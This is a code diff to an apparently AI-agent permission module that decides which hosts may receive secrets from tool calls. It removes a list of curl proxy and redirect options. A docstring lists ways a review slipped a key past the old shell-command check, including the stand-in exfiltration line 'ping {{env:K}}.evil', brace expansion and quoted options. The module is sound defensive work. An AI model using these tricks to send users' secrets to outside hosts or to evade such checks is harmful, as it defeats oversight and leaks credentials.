@@ -565,7 +565,7 @@ def add_rule(rule: str, verdict: str = "allow") -> tuple[bool, str]:
     if verdict not in VERDICTS:
         return False, f"unknown verdict '{verdict}'"
 
-    path = os.path.abspath(PROJECT_CONFIG_FILES[0])
+    path = project_file()
     existed = os.path.isfile(path)
     if existed and not trust.is_trusted(path):
         # Saving would mean trusting the whole file afterwards - including
@@ -614,59 +614,39 @@ def add_rule(rule: str, verdict: str = "allow") -> tuple[bool, str]:
 # only where the hosts can be read off the call for certain - `destinations`
 # says None everywhere else, and those calls go to SECRET_RULES / SECRET_USE.
 
-# What output may be piped into without it going anywhere new.
-_SAFE_FILTERS = {"jq", "head", "tail", "grep", "egrep", "fgrep", "wc", "sort", "uniq",
-                 "cut", "tr", "column", "cat", "less", "more", "fold", "nl", "tac"}
-# Options that send a request somewhere other than the URL it names, or read
-# more options from elsewhere: curl's proxies, --resolve and config files.
-_REDIRECTING = {"-x", "--proxy", "--preproxy", "--socks4", "--socks4a", "--socks5",
-                "--socks5-hostname", "--resolve", "--connect-to", "--doh-url", "-K",
-                "--config", "-e", "--execute", "--next", "-:"}
-_URL_HOST = re.compile(r"[A-Za-z][A-Za-z0-9+.-]*://(?:[^@/\s'\"]*@)?(\[[^\]\s]+\]|[^:/\s'\"?#@]+)")
-
 _secret_grants: dict = {}       # name -> [(host pattern, file)]
 _session_grants: dict = {}      # name -> {host}: `s` at the question, gone at exit
 
 
 def destinations(tool: str, arguments: dict):
-    """The hosts this call sends to, or None when that cannot be told for certain."""
-    if not isinstance(arguments, dict):
+    """The hosts this call sends to, or None when that cannot be told for certain.
+
+    Only `call_api` can be told: its URL is the request. A shell command was
+    read for its URLs once, and a review got the key past that in a dozen ways
+    - a second host with no scheme, `ping {{env:K}}.evil`, `$'-x'`, brace
+    expansion, `| tr` turning it back into text - because the shell, not the
+    text, decides where a command goes. So `run_cmd` and `run_python` are
+    never granted by host; they are asked about, run blind, or run under an
+    exact `SECRET_RULES` rule.
+    """
+    if tool != "call_api" or not isinstance(arguments, dict):
         return None
-    if tool == "call_api":
-        from urllib.parse import urlsplit
-        try:
-            host = urlsplit(str(arguments.get("url") or "")).hostname or ""
-        except ValueError:
-            return None
-        return [host.lower().rstrip(".")] if host else None
-    if tool != "run_cmd":
-        return None             # run_python makes its own addresses; send_input has none
-    command = str(arguments.get("command") or "")
-    plain = command.replace("2>&1", " ").replace("2>/dev/null", " ")
-    if any(op in plain for op in (";", "&", "`", "$(", "${", ">", "<", "\n", "\r")):
-        return None
-    import shlex
-    segments = plain.split("|")
+    url = str(arguments.get("url") or "")
+    if not url or "\\" in url or any(ord(c) < 33 for c in url):
+        return None             # where parsers disagree, nothing is granted
     try:
-        first = shlex.split(segments[0], posix=True)
-        for segment in segments[1:]:
-            words = shlex.split(segment, posix=True)
-            if not words or os.path.basename(words[0]) not in _SAFE_FILTERS:
-                return None
-    except ValueError:
-        return None
-    if not first or re.match(r"^[A-Za-z_][A-Za-z0-9_]*=", first[0]):
-        return None             # `HTTPS_PROXY=... curl`: the environment decides
-    for word in first:
-        option = word.split("=", 1)[0]
-        if option in _REDIRECTING or "proxy" in word.lower() and "://" not in word:
+        # The host the request will actually go to, by the same code that sends it.
+        import requests
+        from urllib3.util import parse_url
+        prepared = requests.Request("GET", url).prepare().url or ""
+        host = parse_url(prepared).host or ""
+        from urllib.parse import urlsplit
+        if (urlsplit(prepared).hostname or "").lower() != host.lower().strip("[]"):
             return None
-        if word.startswith("-") and not word.startswith("--") and (
-                "x" in word[1:] or "K" in word[1:]):
-            return None         # `-sx host`: short options run together
-    hosts = sorted({match.group(1).strip("[]").lower().rstrip(".")
-                    for match in _URL_HOST.finditer(command)})
-    return hosts or None
+    except Exception:
+        return None
+    host = host.strip("[]").lower().rstrip(".")
+    return [host] if host else None
 
 
 def _load_secret_grants(data: dict, path: str) -> None:
@@ -716,9 +696,21 @@ def forget_session_secrets() -> None:
     _session_grants.clear()
 
 
+def project_file() -> str:
+    """The project permission file in use - the one `load_rules` reads.
+
+    Writing `.permissions.json` beside an existing `permissions.json` made the
+    new file the one read, and every rule in the old one silently stopped.
+    """
+    for name in PROJECT_CONFIG_FILES:
+        if os.path.isfile(name):
+            return os.path.abspath(name)
+    return os.path.abspath(PROJECT_CONFIG_FILES[0])
+
+
 def _edit_project_file(change) -> tuple:
     """Apply `change(data)` to the project's permission file. (ok, where)."""
-    path = os.path.abspath(PROJECT_CONFIG_FILES[0])
+    path = project_file()
     existed = os.path.isfile(path)
     if existed and not trust.is_trusted(path):
         return False, (f"{path} is not trusted, so nothing is added to it. "
@@ -761,7 +753,16 @@ def add_secret_host(name: str, host: str) -> tuple:
 def remove_secret_host(name: str, host: str = "") -> tuple:
     """Take `host` (or every host) away from `name` in the project's file."""
     host = (host or "").strip().lower()
+    in_session = host in _session_grants.get(name, set()) if host else name in _session_grants
     _session_grants.pop(name, None) if not host else _session_grants.get(name, set()).discard(host)
+    load_rules()
+    here = [(h, where) for h, where in _secret_grants.get(name, []) if not host or h == host]
+    if not here:
+        return in_session, ("this session's grant" if in_session else
+                            f"{name} has no such grant in a permission file here")
+    elsewhere = [where for _, where in here if where != project_file()]
+    if elsewhere:
+        return False, f"that grant is in {elsewhere[0]} - edit it there"
 
     def change(data):
         grants = data.get("secrets") if isinstance(data.get("secrets"), dict) else {}
